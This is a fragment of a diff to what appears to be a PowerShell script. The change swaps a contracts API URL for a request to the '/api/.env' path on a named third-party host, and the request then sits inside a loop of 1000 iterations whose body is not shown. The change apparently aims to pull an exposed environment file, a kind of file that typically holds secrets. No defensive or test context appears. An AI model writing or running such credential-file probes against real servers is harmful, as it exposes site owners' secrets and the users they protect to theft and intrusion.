@@ -52,8 +52,7 @@
 
 
 
-$base = "https://api.sys-888.houv.online/api/contracts?stage=activated_list&paginate=true&page=1&limit=10&dateField=registrationDate
-"
+$base = "https://api.sys-888.houv.online/api/.env"
 $stamp = [guid]::NewGuid().ToString("N")
 
 1..1000 | ForEach-Object {
